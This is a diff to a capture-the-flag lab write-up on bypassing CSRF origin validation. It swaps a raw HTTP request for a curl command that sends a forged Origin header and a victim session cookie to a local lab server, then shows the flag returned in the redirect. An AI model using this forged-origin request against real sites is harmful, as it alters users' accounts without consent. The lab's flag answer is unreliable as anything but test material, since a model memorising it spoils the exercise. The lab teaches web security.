@@ -292,24 +292,24 @@ Replaying the update as `GET /profile/me/settings?first_name=x&...` does not
 change the profile: GET only displays the form.
 
 The real update is `POST /profile/me/settings`, with `first_name`,
-`last_name`, and `campus`. The request is sent again from Repeater with a
+`last_name`, and `campus`. A student session then sends that POST with a
 forged `Origin`:
 
-<p align="center">
-  <img src="10-csrf-origin-validation/Resources/csrf_origin2.png" alt="App Screenshot" width="900">
-</p>
-
-```text
-POST /profile/me/settings HTTP/1.1
-Origin: https://example.com
-Cookie: session=<jdoe's session>
-...
-
-first_name=CSRF_ORIGIN_TEST&last_name=Doe&campus=Wilcity
+```bash
+curl -i -X POST 'http://localhost:4942/profile/me/settings' \
+  -H 'Origin: https://example.com' \
+  -b 'session=<jdoe session>' \
+  --data-urlencode 'first_name=CSRF_ORIGIN_TEST' \
+  --data-urlencode 'last_name=Doe' \
+  --data-urlencode 'campus=Wilcity'
 ```
 
 The server answers 302 back to the settings page. The flag is in that
 redirect:
+
+<p align="center">
+  <img src="10-csrf-origin-validation/Resources/csrf_origin2.png" alt="App Screenshot" width="900">
+</p>
 
 ```text
 location: /profile/me/settings?csrf_flag=FLAG%7Bcsrf_4ny_0r1g1n_1s_w3lc0m3%7D
